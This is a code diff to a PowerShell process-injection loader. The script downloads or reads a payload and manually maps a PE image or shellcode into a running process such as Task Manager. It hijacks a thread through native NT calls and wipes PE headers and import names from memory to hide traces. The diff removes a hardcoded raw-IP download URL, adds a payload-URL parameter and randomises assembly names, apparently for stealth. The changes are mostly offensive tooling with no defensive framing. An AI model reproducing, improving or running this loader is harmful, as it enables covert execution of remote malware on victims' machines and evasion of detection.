@@ -1,6 +1,7 @@
 param(
     [string]$TargetProcess = 'taskmgr',
     [string]$PayloadPath = '',
+    [string[]]$PayloadUrl = @(),
     [int]$ObserveSeconds = 30,
     [bool]$SeedNullGlobals = $true,
     [int[]]$SeedGlobalRvas = @(0x1DEA30),
@@ -12,21 +13,56 @@ chcp 65001 | Out-Null
 [Console]::OutputEncoding = [System.Text.UTF8Encoding]::new($false)
 $OutputEncoding = [Console]::OutputEncoding
 
-
 $ErrorActionPreference = 'Stop'
 
-$PayloadUrls = @(
-    "http://67.217.63.103:3000/api/download"
-)
+$PayloadUrls = @($PayloadUrl)
 
 $esc = [char]27
-$sgr = @{
-    Reset     = $esc + '[0m'
-    Timestamp = $esc + '[38;2;137;96;115m'
-    Body      = $esc + '[38;2;148;114;173m'
-    Warn      = $esc + '[38;2;230;180;80m'
-    Error     = $esc + '[38;2;230;90;90m'
+
+function HexToRgb {
+    param([string]$H)
+    @(
+        [Convert]::ToInt32($H.Substring(1, 2), 16)
+        [Convert]::ToInt32($H.Substring(3, 2), 16)
+        [Convert]::ToInt32($H.Substring(5, 2), 16)
+    )
 }
+
+$Palette = @{
+    Timestamp = '#896073'
+    Body      = '#9472AD'
+    Warn      = '#E6B450'
+    Error     = '#E65A5A'
+}
+
+$sgr = @{ Reset = $esc + '[0m' }
+foreach ($k in $Palette.Keys) {
+    $sgr[$k] = $esc + '[38;2;' + ((HexToRgb $Palette[$k]) -join ';') + 'm'
+}
+
+$GradientHex = @('#D596FF', '#9472AD', '#5E8FF0', '#38D9F0')
+
+$Gradient = New-Object System.Collections.Generic.List[object]
+foreach ($h in $GradientHex) { $Gradient.Add([int[]](HexToRgb $h)) }
+
+function Get-GradientColor {
+    param([double]$T)
+
+    $T = [Math]::Max(0, [Math]::Min(1, $T))
+    $pos = $T * ($Gradient.Count - 1)
+    $i = [Math]::Min([int][Math]::Floor($pos), $Gradient.Count - 2)
+    $f = $pos - $i
+    $a = $Gradient[$i]
+    $b = $Gradient[$i + 1]
+
+    [int[]]@(
+        [int]($a[0] + ($b[0] - $a[0]) * $f)
+        [int]($a[1] + ($b[1] - $a[1]) * $f)
+        [int]($a[2] + ($b[2] - $a[2]) * $f)
+    )
+}
+
+$tag = [Guid]::NewGuid().ToString('N').Substring(0, 10)
 
 $arrowSweep      = 10
 $script:LogSteps = 0
@@ -36,9 +72,9 @@ $script:stubRx   = $false
 $script:Ansi = $false
 if (-not $env:NO_COLOR) {
     try {
-        $conAsm  = [System.AppDomain]::CurrentDomain.DefineDynamicAssembly([System.Reflection.AssemblyName]::new('ConVT'), [System.Reflection.Emit.AssemblyBuilderAccess]::Run)
-        $conMod  = $conAsm.DefineDynamicModule('ConVT')
-        $conType = $conMod.DefineType('ConMode', [System.Reflection.TypeAttributes]::Public -bor [System.Reflection.TypeAttributes]::Abstract -bor [System.Reflection.TypeAttributes]::Sealed)
+        $conAsm  = [System.AppDomain]::CurrentDomain.DefineDynamicAssembly([System.Reflection.AssemblyName]::new($tag), [System.Reflection.Emit.AssemblyBuilderAccess]::Run)
+        $conMod  = $conAsm.DefineDynamicModule($tag)
+        $conType = $conMod.DefineType($tag, [System.Reflection.TypeAttributes]::Public -bor [System.Reflection.TypeAttributes]::Abstract -bor [System.Reflection.TypeAttributes]::Sealed)
         $conCtor = [System.Runtime.InteropServices.DllImportAttribute].GetConstructor(@([string]))
 
         $m1 = $conType.DefineMethod('GetStdHandle',   [System.Reflection.MethodAttributes]'Public,Static,PinvokeImpl', [IntPtr], [Type[]]@([Int32]))
@@ -70,7 +106,6 @@ try { [Console]::SetBufferSize($consoleWidth, $scrollRows) } catch { }
 try { [Console]::SetWindowSize($consoleWidth, $consoleHeight) } catch { }
 
 Clear-Host
-$esc = [char]27
 
 $bannerGlyphs = @{
     '#' = [char]0x2588
@@ -104,34 +139,6 @@ $bannerWidth = ($banner | ForEach-Object {
 $bannerPad = 0
 try { $bannerPad = [Math]::Max(0, [int](($Host.UI.RawUI.WindowSize.Width - $bannerWidth) / 2)) } catch { }
 
-$bannerGradient = @(
-    ,@(213, 150, 255)
-    ,@(148, 114, 173)
-    ,@(94, 143, 240)
-    ,@(56, 217, 240)
-)
-
-function Get-GradientColor {
-    param([double]$T)
-
-    $T = [Math]::Max(0, [Math]::Min(1, $T))
-    $position = $T * ($bannerGradient.Count - 1)
-    $index = [Math]::Min(
-        [int][Math]::Floor($position),
-        $bannerGradient.Count - 2
-    )
-
-    $fraction = $position - $index
-    $from = $bannerGradient[$index]
-    $to = $bannerGradient[$index + 1]
-
-    @(
-        [int]($from[0] + ($to[0] - $from[0]) * $fraction)
-        [int]($from[1] + ($to[1] - $from[1]) * $fraction)
-        [int]($from[2] + ($to[2] - $from[2]) * $fraction)
-    )
-}
-
 Clear-Host
 Write-Host ''
 
@@ -148,9 +155,7 @@ foreach ($line in $banner) {
             continue
         }
 
-        $rgb = Get-GradientColor (
-            $i / [double]$bannerWidth
-        )
+        $rgb = Get-GradientColor ($i / [double]$bannerWidth)
 
         [void]$builder.Append(
             "$esc[38;2;$($rgb[0]);$($rgb[1]);$($rgb[2])m"
@@ -159,7 +164,7 @@ foreach ($line in $banner) {
         [void]$builder.Append($glyph)
     }
 
-    [void]$builder.Append("$esc[0m")
+    [void]$builder.Append($esc + '[0m')
 
     [Console]::WriteLine($builder.ToString())
 }
@@ -290,6 +295,7 @@ if ($PayloadPath) {
     $payloadBytes = [System.IO.File]::ReadAllBytes($PayloadPath)
     Log "Size: $($payloadBytes.Length) bytes" "Success"
 } else {
+    if ($PayloadUrls.Count -eq 0) { Log "No payload source - pass -PayloadPath or -PayloadUrl" "Error"; exit 1 }
     Log "Downloading" "Step"
     foreach ($u in $PayloadUrls) {
         try {
@@ -310,10 +316,10 @@ $null = [System.Reflection.AssemblyName]
 $null = [System.Reflection.Emit.DynamicMethod]
 
 try {
-    $assemblyName = New-Object System.Reflection.AssemblyName('Win32API')
+    $assemblyName = New-Object System.Reflection.AssemblyName($tag)
     $assemblyBuilder = [System.AppDomain]::CurrentDomain.DefineDynamicAssembly($assemblyName, [System.Reflection.Emit.AssemblyBuilderAccess]::Run)
-    $moduleBuilder = $assemblyBuilder.DefineDynamicModule('Win32APIModule')
-    $typeBuilder = $moduleBuilder.DefineType('NativeApi', [System.Reflection.TypeAttributes]::Public -bor [System.Reflection.TypeAttributes]::Abstract -bor [System.Reflection.TypeAttributes]::Sealed)
+    $moduleBuilder = $assemblyBuilder.DefineDynamicModule($tag)
+    $typeBuilder = $moduleBuilder.DefineType($tag, [System.Reflection.TypeAttributes]::Public -bor [System.Reflection.TypeAttributes]::Abstract -bor [System.Reflection.TypeAttributes]::Sealed)
 
     $dllImportCtor = [System.Runtime.InteropServices.DllImportAttribute].GetConstructor(@([string]))
     $dllSetLastError = [System.Runtime.InteropServices.DllImportAttribute].GetField('SetLastError')
@@ -327,23 +333,22 @@ try {
     }
 
     PI 'NtWriteVirtualMemory'    'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr],[Byte[]],[UIntPtr],[UIntPtr].MakeByRefType())
+    PI 'NtReadVirtualMemory'     'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr],[Byte[]],[UIntPtr],[UIntPtr].MakeByRefType())
     PI 'NtAllocateVirtualMemory' 'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr].MakeByRefType(),[IntPtr],[IntPtr].MakeByRefType(),[UInt32],[UInt32])
     PI 'NtProtectVirtualMemory'  'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr].MakeByRefType(),[IntPtr].MakeByRefType(),[UInt32],[UInt32].MakeByRefType())
     PI 'NtFreeVirtualMemory'     'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr].MakeByRefType(),[IntPtr].MakeByRefType(),[UInt32])
     PI 'NtCreateThreadEx'        'ntdll.dll' ([Int32]) @([IntPtr].MakeByRefType(),[UInt32],[IntPtr],[IntPtr],[IntPtr],[IntPtr],[UInt32],[IntPtr],[IntPtr],[IntPtr],[IntPtr])
     PI 'NtClose'                 'ntdll.dll' ([Int32]) @([IntPtr])
     PI 'NtWaitForSingleObject'   'ntdll.dll' ([Int32]) @([IntPtr],[Bool],[IntPtr])
+    PI 'NtGetContextThread'      'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr])
+    PI 'NtSetContextThread'      'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr])
+    PI 'NtResumeThread'          'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr].MakeByRefType())
     PI 'OpenProcess'             'kernel32.dll' ([IntPtr]) @([UInt32],[Bool],[UInt32])
     PI 'FlushInstructionCache'   'kernel32.dll' ([Bool]) @([IntPtr],[IntPtr],[UIntPtr])
     PI 'LoadLibraryA'            'kernel32.dll' ([IntPtr]) @([string])
     PI 'GetProcAddress'          'kernel32.dll' ([IntPtr]) @([IntPtr],[IntPtr])
     PI 'GetExitCodeThread'       'kernel32.dll' ([Bool]) @([IntPtr],[UInt32].MakeByRefType())
     PI 'CreateRemoteThread'      'kernel32.dll' ([IntPtr]) @([IntPtr],[IntPtr],[UIntPtr],[IntPtr],[IntPtr],[UInt32],[UInt32].MakeByRefType())
-    PI 'NtReadVirtualMemory'     'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr],[Byte[]],[UIntPtr],[UIntPtr].MakeByRefType())
-
-    PI 'NtGetContextThread'      'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr])
-    PI 'NtSetContextThread'      'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr])
-    PI 'NtResumeThread'          'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr].MakeByRefType())
 
     $nativeType = $typeBuilder.CreateType()
 } catch {
@@ -359,27 +364,6 @@ function Sym {
     $p = [System.Runtime.InteropServices.Marshal]::StringToHGlobalAnsi([string]$Name)
     try   { return $nt::GetProcAddress($Module, $p) }
     finally { [Runtime.InteropServices.Marshal]::FreeHGlobal($p) }
-}
-
-function Thunks {
-    param($nt, [IntPtr]$mod, [byte[]]$img, [int]$wOff, [int]$fOff, [string]$dllName, $scrub, [string]$kind)
-    while ($true) {
-        $thunk = [BitConverter]::ToUInt64($img, $wOff)
-        if ($thunk -eq 0) { break }
-        if (($thunk -shr 63) -eq 1) {
-            $funcAddr = Sym $nt $mod ([int]($thunk -band 0xFFFF))
-        } else {
-            $hintRVA = [int]($thunk -band 0xFFFFFFFF)
-            $hnEnd = $hintRVA + 2
-            while ($hnEnd -lt $img.Length -and $img[$hnEnd] -ne 0) { $hnEnd++ }
-            $fname = [System.Text.Encoding]::ASCII.GetString($img, ($hintRVA + 2), ($hnEnd - $hintRVA - 2))
-            $scrub.Add(@($hintRVA, ($hnEnd - $hintRVA)))
-            $funcAddr = Sym $nt $mod $fname
-        }
-        if ($funcAddr -eq [IntPtr]::Zero) { throw "cannot resolve $kind from $dllName" }
-        [Array]::Copy([BitConverter]::GetBytes($funcAddr.ToInt64()), 0, $img, $fOff, 8)
-        $fOff += 8; $wOff += 8
-    }
 }
 
 $script:zeroTimeout = [Runtime.InteropServices.Marshal]::AllocHGlobal(8)
@@ -429,6 +413,27 @@ function Prot {
     $old = [UInt32]0
     $sts = $nt::NtProtectVirtualMemory($procHandle, [ref]$a, [ref]$s, $protect, [ref]$old)
     if ($sts -ne 0) { throw "NtProtectVirtualMemory failed 0x$(($sts -band 0xFFFFFFFF).ToString('X'))" }
+}
+
+function Thunks {
+    param($nt, [IntPtr]$mod, [byte[]]$img, [int]$wOff, [int]$fOff, [string]$dllName, $scrub, [string]$kind)
+    while ($true) {
+        $thunk = [BitConverter]::ToUInt64($img, $wOff)
+        if ($thunk -eq 0) { break }
+        if (($thunk -shr 63) -eq 1) {
+            $funcAddr = Sym $nt $mod ([int]($thunk -band 0xFFFF))
+        } else {
+            $hintRVA = [int]($thunk -band 0xFFFFFFFF)
+            $hnEnd = $hintRVA + 2
+            while ($hnEnd -lt $img.Length -and $img[$hnEnd] -ne 0) { $hnEnd++ }
+            $fname = [System.Text.Encoding]::ASCII.GetString($img, ($hintRVA + 2), ($hnEnd - $hintRVA - 2))
+            $scrub.Add(@($hintRVA, ($hnEnd - $hintRVA)))
+            $funcAddr = Sym $nt $mod $fname
+        }
+        if ($funcAddr -eq [IntPtr]::Zero) { throw "cannot resolve $kind from $dllName" }
+        [Array]::Copy([BitConverter]::GetBytes($funcAddr.ToInt64()), 0, $img, $fOff, 8)
+        $fOff += 8; $wOff += 8
+    }
 }
 
 function Preload {
@@ -486,7 +491,6 @@ function PutStub {
 
 function Wipe {
     param($nt, [IntPtr]$procHandle, $ranges, $sectProt, [Int64]$remoteBase, [int]$imageLength)
-    $bytes = 0
     $skipped = 0
     $dirty = 0
     $checked = 0
@@ -502,7 +506,6 @@ function Wipe {
             Prot $nt $procHandle ([IntPtr]$pageStart) ($pageEnd - $pageStart) 0x04
             WMem $nt $procHandle ([IntPtr]($remoteBase + $rva)) (New-Object byte[] $len)
             Prot $nt $procHandle ([IntPtr]$pageStart) ($pageEnd - $pageStart) $prot
-            $bytes += $len
             $back = RMem $nt $procHandle ([IntPtr]($remoteBase + $rva)) $len
             if ($null -ne $back) {
                 $checked++
@@ -512,7 +515,7 @@ function Wipe {
             $skipped++
         }
     }
-    return @($bytes, $skipped, $dirty, $checked)
+    return @($skipped, $dirty, $checked)
 }
 
 function Call {
@@ -659,7 +662,6 @@ function Run {
         throw "$Label : NtResumeThread failed 0x$(($sts -band 0xFFFFFFFF).ToString('X'))"
     }
     $null = $nt::NtClose($hThread)
-    return $thunkAddr
 }
 
 function Map {
@@ -797,29 +799,14 @@ function Map {
         }
     }
 
-    $stubText = [System.Text.Encoding]::ASCII.GetBytes('This program cannot be run in DOS mode')
-    $stubLen  = $stubText.Length
-    for ($p = 0; $p -lt (0x400 - $stubLen); $p++) {
-        $hit = $true
-        for ($j = 0; $j -lt $stubLen; $j++) { if ($img[$p + $j] -ne $stubText[$j]) { $hit = $false; break } }
-        if ($hit) {
-            for ($j = 0; $j -lt $stubLen; $j++) { $img[$p + $j] = 0 }
-        }
-    }
     $richPos = -1
     for ($p = 0x40; $p -lt ([int]$lfanew - 8); $p++) {
-        if ($img[$p] -eq 0x52 -and $img[$p + 1] -eq 0x69 -and $img[$p + 2] -eq 0x63 -and $img[$p + 3] -eq 0x68) { $richPos = $p; break }
+        if ($img[$p] -eq 0x52 -and $img[$p+1] -eq 0x69 -and $img[$p+2] -eq 0x63 -and $img[$p+3] -eq 0x68) { $richPos = $p; break }
     }
-    if ($richPos -gt 0x40) {
-        $richKey = U32 $img ($richPos + 4)
-        $dansPos = -1
-        for ($p = $richPos - 4; $p -ge 0x40; $p -= 4) {
-            if (((U32 $img $p) -bxor $richKey) -eq 0x536E6144) { $dansPos = $p; break }
-        }
-        if ($dansPos -ge 0x40) {
-            for ($i = $dansPos; $i -lt ($richPos + 8); $i++) { $img[$i] = 0 }
-        }
-    }
+    $blankEnd = [int]$lfanew
+    if ($richPos -gt 0x40) { $blankEnd = $richPos + 8 }
+    if ($blankEnd -gt $img.Length) { $blankEnd = $img.Length }
+    for ($i = 0x40; $i -lt $blankEnd; $i++) { $img[$i] = 0 }
 
     WMem $nt $procHandle $imgAddr $img
     if ($sizeOfHeaders -gt 0) { Prot $nt $procHandle $imgAddr $sizeOfHeaders 0x04 }
@@ -931,7 +918,7 @@ function Map {
     }
 
     $entryAddr = [IntPtr]($remoteBase + $entryRVA)
-    $thunkAddr = Run -nt $nt -procHandle $procHandle -entry $entryAddr -tlsIndex $tlsIndex -tlsBlock $tlsBlock -Label "entry"
+    Run -nt $nt -procHandle $procHandle -entry $entryAddr -tlsIndex $tlsIndex -tlsBlock $tlsBlock -Label "entry"
     Log "Thread was hijacked" "Success"
 
     Start-Sleep -Seconds 8
@@ -945,8 +932,8 @@ function Map {
     $allNames.AddRange($scrubDelay)
     if ($allNames.Count -gt 0 -and (Alive $nt $procHandle)) {
         $wr = Wipe $nt $procHandle $allNames $sectProt $remoteBase $img.Length
-        $skipped = $wr[1]
-        Log ("Scrubbed {0}/{1}{2}" -f ($wr[3] - $wr[2]), $wr[3],
+        $skipped = $wr[0]
+        Log ("Scrubbed {0}/{1}{2}" -f ($wr[2] - $wr[1]), $wr[2],
             $(if ($skipped -gt 0) { " ($skipped skipped)" } else { '' })) "Step"
     }
 
@@ -968,11 +955,10 @@ function Map {
 }
 
 function Nice {
-    param([string]$name)
-    switch ($name.ToLower()) {
-        'taskmgr' { 'Task Manager' }
-        default   { $name }
-    }
+    param($Proc)
+    $d = $Proc.Description
+    if ([string]::IsNullOrWhiteSpace($d)) { return $Proc.ProcessName }
+    return $d
 }
 
 function Open {
@@ -980,18 +966,18 @@ function Open {
     $proc = Get-Process $name -ErrorAction SilentlyContinue | Select-Object -First 1
     if (-not $proc) {
         try { Start-Process $name } catch { return $null }
-        Log "$(Nice $name) opened" "Step"
         $t = 0
         while (-not ($proc = Get-Process $name -ErrorAction SilentlyContinue) -and $t -lt 40) {
             Start-Sleep -Milliseconds 250; $t++
         }
+        if ($proc) { Log "$(Nice $proc) opened" "Step" }
     }
-    if (-not $proc) { Log "Failed to find $(Nice $name)" "Error"; return $null }
+    if (-not $proc) { Log "Failed to find $name" "Error"; return $null }
 
     $full = $nt::OpenProcess(0x1F0FFF, $false, $proc.Id)
     $err  = [Runtime.InteropServices.Marshal]::GetLastWin32Error()
     if ($full -eq [IntPtr]::Zero) {
-        Log "Cannot open $(Nice $name): win32 error $err" "Error"
+        Log "Cannot open $(Nice $proc): win32 error $err" "Error"
         return $null
     }
     return @{ proc = $proc; handle = $full }
@@ -1001,14 +987,12 @@ $opened = Open -nt $nativeType -name $TargetProcess
 if (-not $opened) { Log "No usable target process" "Error"; exit }
 $p = $opened.proc
 $h = $opened.handle
-$targetName = Nice $TargetProcess
+$targetName = Nice $p
 if (-not (Alive $nativeType $h)) {
     Log "$targetName is already terminating" "Error"
     exit
 }
 Log "$targetName found" "Success"
-
-$thunkAddr = [IntPtr]::Zero
 
 try {
     if ($payloadBytes[0] -eq 0x4D -and $payloadBytes[1] -eq 0x5A) {
@@ -1023,7 +1007,7 @@ try {
         if ($sts -ne 0) { throw "allocation failed" }
         WMem $nativeType $h $addr $payloadBytes
         $null = $nativeType::FlushInstructionCache($h, $addr, [UIntPtr]::new($payloadBytes.Length))
-        $thunkAddr = Run -nt $nativeType -procHandle $h -entry $addr -Label "shellcode"
+        Run -nt $nativeType -procHandle $h -entry $addr -Label "shellcode"
         Log "Thread was hijacked" "Success"
     }
 } catch {
